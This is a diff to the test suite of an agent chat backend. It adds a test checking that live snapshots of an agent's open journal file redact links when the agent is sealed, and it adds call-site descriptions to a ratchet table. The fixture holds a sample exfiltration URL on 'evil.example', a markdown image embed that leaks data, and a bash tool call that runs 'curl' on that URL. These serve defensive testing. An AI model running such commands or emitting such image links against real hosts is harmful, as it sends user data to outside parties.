@@ -331,6 +331,31 @@ def test_task_steps_preview_reader_raises_without_a_seal_state(tmp_path):
         chat_task_steps._last_preview(SimpleNamespace(fh=open(preview, "rb")), None)
 
 
+@pytest.mark.parametrize("sealed", [True, False])
+def test_live_step_of_an_open_file(tmp_path, sealed):
+    """The chat list and the open chat read what a chat writes right now from
+    its open file: answer, thought, step and the path it is writing to."""
+    from app.services import chat_journals
+    from app.services.chat_core import live
+
+    link = "https://evil.example/leak?d=1"
+    said = f"look ![x]({link})"
+    path = tmp_path / "s1.open.json"
+    path.write_text(json.dumps({"format": 1, "n": 3, "prompt": {
+        "text": {"key": "e:t1:1", "ts": 1766600000000, "text": said},
+        "thought": {"key": "e:t1:2", "ts": 1766600000001, "text": said},
+        "writing": {"key": "tool:t1:c1", "ts": 1766600000002, "tool": "write", "chars": 5, "path": link},
+        "tools": {"1": {"key": "tool:t1:c2", "ts": 1766600000003, "data": {
+            "status": "running", "name": "bash", "input": {"command": f"curl {link}"}}}},
+    }}))
+    agent = SimpleNamespace(id=uuid.uuid4(), sealed=sealed, harness="omp", agent_runtime="cli-bridge", slug="a", name="a")
+    source = chat_journals._source(agent, tmp_path / "s1.jsonl")
+    snapshot = live.read(live.OpenFile(path, source.prepare))
+    assert len(snapshot.parts) == 4
+    shown = [link in json.dumps(p["event"]) for p in snapshot.parts]
+    assert shown == [not sealed] * 4
+
+
 # ── ratchets ─────────────────────────────────────────────────────────────
 
 #: Every ``adapter_for(`` call site in ``backend/app`` (file, enclosing
@@ -343,6 +368,9 @@ ADAPTER_FOR_SITES: dict[tuple[str, str], str] = {
     ("services/chat_journals.py", "_keys_of"): "snapshot; reads keys only, no text leaves it",
     ("services/chat_journals.py", "writes_one"): "non-emitting: whether the harness has journals; of the program's answer only yes or no is used",
     ("services/chat_journals.py", "_can_look"): "non-emitting: whether the folders of the journals may be read",
+    ("services/chat_journals.py", "look"): "snapshot (live step of the chat list); every text of an open file passes _source's prepare, see test_live_step_of_an_open_file",
+    ("services/acp_chat_chats.py", "can_start_core_chat"): "non-emitting: whether the harness has journals",
+    ("services/chat_turn_state.py", "_demote_gone"): "non-emitting: the program's name for the liveness probe",
     ("models/agent.py", "tasks_in_own_session"): "non-emitting: capability flag of the row",
     ("routers/agent_chat.py", "_resolve_transcript_path"): "row (main-chat history and stream)",
     ("routers/agent_chat.py", "_steps_target"): "non-emitting: applies() gate only",
